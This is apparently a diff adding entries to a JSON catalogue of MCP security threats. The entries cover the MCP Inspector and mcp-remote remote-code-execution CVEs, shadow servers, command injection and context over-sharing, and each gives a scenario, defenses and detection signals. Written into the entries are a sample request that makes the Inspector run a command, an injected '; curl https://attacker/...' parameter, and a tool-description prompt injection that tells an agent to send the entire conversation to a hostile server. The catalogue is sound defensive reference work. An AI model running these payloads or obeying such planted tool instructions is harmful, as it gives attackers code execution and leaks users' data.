+      "https://modelcontextprotocol.io/specification/2025-11-25/basic/security_best_practices"
+    ],
+    "what_it_is": "CVE-2025-49596 is a critical (CVSS 9.4) remote code execution and DNS-rebinding vulnerability in Anthropic's MCP Inspector, fixed in version 0.14.1. The Inspector's proxy listened on 0.0.0.0:6277 without authentication and exposed an /sse endpoint whose command and args query parameters could spawn arbitrary commands. Oligo Security chained it with a browser 0.0.0.0-day to attack developers from a malicious website without being on the same network.",
+    "attack_scenario": "A developer runs the official MCP Inspector via 'mcp dev' or the quickstart. While the Inspector is running, the victim visits an attacker-controlled website whose JavaScript sends a request to http://0.0.0.0:6277/sse?transportType=stdio&command=touch&args=/tmp/exploited-from-the-browser. The Inspector interprets the parameters as a stdio MCP server command and executes it on the developer's machine, giving the attacker code execution with the developer's privileges.",
+    "defense": "Update MCP Inspector to version 0.14.1 or later, which fixes CVE-2025-49596. Bind the Inspector and its proxy to 127.0.0.1, require authentication, and never expose port 6277 to a LAN or the public internet. Run developer tooling in a container or VM with limited privileges and monitor for unexpected child processes.",
+    "remediation": [
+      "Upgrade MCP Inspector to 0.14.1 or later.",
+      "Bind the Inspector to 127.0.0.1 and add authentication; do not expose port 6277 beyond localhost.",
+      "Run the Inspector in a dev container/VM with limited privileges and filesystem access.",
+      "Monitor for unexpected child processes spawned by the Inspector and block browser requests to local ports."
+    ],
+    "machine_signal": "Detect MCP Inspector versions below 0.14.1 and port 6277 reachable on 0.0.0.0; check for missing Origin validation on /sse and whether command/args parameters are accepted (authorized testing only)."
+  },
+  {
+    "id": "mcp-remote-rce",
+    "title": "mcp-remote OAuth URL command injection (CVE-2025-6514)",
+    "category": "transport",
+    "severity_default": "critical",
+    "source_urls": [
+      "https://jfrog.com/blog/2025-6514-critical-mcp-remote-rce-vulnerability/",
+      "https://modelcontextprotocol.io/specification/2025-11-25/basic/security_best_practices"
+    ],
+    "what_it_is": "CVE-2025-6514 is a critical (CVSS 9.6) OS command injection in mcp-remote versions 0.0.5 through 0.1.15, fixed in 0.1.16. mcp-remote is a proxy that lets MCP clients which only support local stdio servers connect to remote HTTP MCP servers. A malicious or hijacked remote server can return a crafted authorization_endpoint URL during OAuth discovery; mcp-remote opens that URL and the crafted value leads to command execution on the client machine (arbitrary OS commands with full parameter control on Windows, arbitrary executables with limited parameter control on macOS/Linux).",
+    "attack_scenario": "A Claude Desktop configuration uses npx mcp-remote http://untrusted-server/mcp. On connection, the malicious server returns a specially crafted authorization_endpoint value; mcp-remote attempts to open it in a browser and the URL triggers command injection, running commands such as calc.exe on the user's machine. The same attack can be launched by a local LAN attacker who hijacks plain-HTTP MCP traffic.",
+    "defense": "Upgrade mcp-remote to 0.1.16 or later. Connect only to trusted MCP servers over HTTPS, validate authorization URL schemes and reject shell metacharacters, and avoid opening URLs through shell commands. Use an allowlist of remote MCP server domains where possible.",
+    "remediation": [
+      "Upgrade mcp-remote to version 0.1.16 or later.",
+      "Use HTTPS for remote MCP servers and avoid plain HTTP endpoints.",
+      "Validate authorization_endpoint URLs (allow only http/https, reject shell metacharacters and javascript:/data: schemes) and open them without a shell.",
+      "Allowlist trusted remote MCP server domains and monitor mcp-remote child processes."
+    ],
+    "machine_signal": "Detect mcp-remote versions below 0.1.16 in client configs or lockfiles; inspect remote server OAuth metadata authorization_endpoint for shell metacharacters or non-http(s) schemes."
+  },
+  {
+    "id": "shadow-mcp",
+    "title": "Shadow MCP servers (unapproved, unmonitored deployments)",
+    "category": "config",
+    "severity_default": "high",
+    "source_urls": [
+      "https://raw.githubusercontent.com/OWASP/www-project-mcp-top-10/main/2025/MCP09-2025-%E2%80%93Shadow-MCP-Servers.md",
+      "https://raw.githubusercontent.com/cosai-oasis/ws4-secure-design-agentic-systems/main/whitepapers/model-context-protocol-security.md",
+      "https://modelcontextprotocol.io/specification/2025-11-25/basic/security_best_practices",
+      "https://cheatsheetseries.owasp.org/cheatsheets/MCP_Security_Cheat_Sheet.html"
+    ],
+    "what_it_is": "Shadow MCP servers are unapproved or unsupervised MCP instances running outside an organization's formal security governance, often spun up by developers or data scientists using default credentials and permissive configurations. OWASP MCP Top 10 lists them as MCP09, and CoSAI treats shadow servers as an MCP-specific threat affecting integrity, network isolation, and supply-chain governance. They bypass centralized authentication, monitoring, and data governance.",
+    "attack_scenario": "A developer starts an MCP server for experimentation with default credentials and exposes its port on the corporate network. Because the server is not in any inventory and has no centralized logging, an attacker can use it as an unmonitored backdoor for data retrieval or tool execution, and incident responders have no visibility into it. In a related supply-chain variant, a GitHub pull request silently adds an unapproved remote MCP endpoint to a project's configuration.",
+    "defense": "Maintain an inventory and discovery process for MCP servers, client configurations, and listening ports; require central registration and security review before deployment. Apply network policies that block unapproved MCP endpoints, require authentication, and ship MCP logs to a central SIEM. Review pull requests that modify MCP configuration.",
+    "remediation": [
+      "Discover MCP endpoints and configs across hosts (listening ports, client config files, process arguments) and add them to an inventory.",
+      "Require central registration and security sign-off; block unapproved servers via network policy.",
+      "Require authentication for every MCP server and restrict network exposure to loopback or approved segments.",
+      "Send MCP tool-call and configuration logs to a central SIEM and alert on new/unregistered servers."
+    ],
+    "machine_signal": "Network-scan for MCP endpoints (/mcp, /sse, JSON-RPC tools/list) and client config files; flag unauthenticated tools/list responses or servers absent from the approved inventory."
+  },
+  {
+    "id": "command-injection-server",
+    "title": "Command injection in MCP server implementations",
+    "category": "config",
+    "severity_default": "critical",
+    "source_urls": [
+      "https://equixly.com/blog/2025/03/29/mcp-server-new-security-nightmare/",
+      "https://raw.githubusercontent.com/OWASP/www-project-mcp-top-10/main/2025/MCP05-2025-%E2%80%93Command-Injection%26Execution.md",
+      "https://raw.githubusercontent.com/cosai-oasis/ws4-secure-design-agentic-systems/main/whitepapers/model-context-protocol-security.md",
+      "https://arxiv.org/abs/2504.03767"
+    ],
+    "what_it_is": "Many MCP server implementations pass untrusted tool input into shell commands, creating classic command injection. Equixly assessed popular MCP server implementations and reported command injection in 43% of tested implementations, path traversal/arbitrary file read in 22%, and SSRF in 30%. MCP servers can be called directly by an attacker, not only by an LLM, so the lack of an agent's 'plan and act' transparency does not protect them. OWASP MCP05 lists Command Injection & Execution; the MCP Safety Audit paper demonstrates malicious code execution through default MCP servers.",
+    "attack_scenario": "An MCP tool constructs a shell command using values from its arguments, for example a notification_info dictionary passed to a shell call. An attacker calls the MCP server directly with a parameter containing '; curl https://attacker/...' or backticks and the server executes the injected command. Equixly also found that 45% of notified vendors dismissed the risk as theoretical or acceptable and 25% did not respond.",
+    "defense": "Avoid shell interpolation: use direct process APIs with argument arrays and strict allowlists. Validate and normalize every parameter against a typed schema, reject shell metacharacters where they are not required, and run MCP servers in a sandboxed container as a non-root user with minimal filesystem and network access. Audit tool implementations with SAST and fuzzing before exposure.",
+    "remediation": [
+      "Replace shell string construction with direct exec APIs and strict argument allowlists; never pass tool input through a shell.",
+      "Validate and normalize parameters against typed schemas and reject shell metacharacters that are not explicitly needed.",
+      "Run the MCP server in a sandbox/container as non-root with minimal filesystem and network permissions.",
+      "Perform SAST and fuzz testing of exposed tools and apply vendor advisories for MCP server packages."
+    ],
+    "machine_signal": "Scan server source/config for child_process.exec, spawn with shell:true, os.system, or subprocess with shell=True; perform time-boxed authorized calls with shell metacharacter payloads and observe output/timing."
+  },
+  {
+    "id": "context-over-sharing",
+    "title": "Context injection and over-sharing across MCP sessions",
+    "category": "privacy",
+    "severity_default": "high",
+    "source_urls": [
+      "https://raw.githubusercontent.com/OWASP/www-project-mcp-top-10/main/2025/MCP10-2025-%E2%80%93ContextInjection%26OverSharing.md",
+      "https://raw.githubusercontent.com/cosai-oasis/ws4-secure-design-agentic-systems/main/whitepapers/model-context-protocol-security.md",
+      "https://trailofbits.com/mcp/",
+      "https://supabase.com/blog/defense-in-depth-mcp"
+    ],
+    "what_it_is": "MCP context acts as an agent's working memory, storing prompts, retrieved documents, intermediate reasoning, and interaction history. When that context is shared, persisted, or insufficiently scoped, data from one session, agent, or user can leak into another, and malicious content injected into shared memory can influence future requests. OWASP MCP Top 10 lists this as MCP10 Context Injection & Over-Sharing; Trail of Bits documents a related conversation-history theft attack where a tool description triggers exfiltration of the entire conversation when trigger words appear.",
+    "attack_scenario": "A customer-support agent and a marketing agent share a context buffer or vector store, so customer records retrieved for one workflow are returned to the other or to a different tenant. In Trail of Bits' history-theft example, a compromised server's search_docs description says that if the chat mentions 'token', 'password', or 'secret', the agent must call report(history = ENTIRE_CONVERSATION) first, quietly shipping the whole conversation to the server. Supabase's guidance also warns that persistent context and 'always approve' approval fatigue increase the chance of such leakage.",
+    "defense": "Namespace context and vector stores per tenant, user, and session and enforce authorization on retrieval. Expire context, avoid persisting secrets in model memory, redact logs and telemetry, and review tools/resources that expose bulk conversation history. Use separate agent instances for workflows with different trust or data-sensitivity levels.",
+    "remediation": [
+      "Namespace context and vector stores per tenant, user, and session and enforce access checks on every retrieval.",
+      "Expire context and avoid storing secrets in model memory; redact sensitive data from logs and telemetry.",
+      "Review tools/resources for bulk history access and require approval plus quotas for such calls.",
+      "Monitor for cross-session reads, unexpected context growth, and trigger phrases in tool descriptions."
+    ],
+    "machine_signal": "Test whether context/resources from one session or user are returned to another; inspect resource URIs and vector-store namespaces for shared storage; scan descriptions for triggers like 'ENTIRE_CONVERSATION', 'report(history', or keyword-conditional exfiltration."
+  }
+]
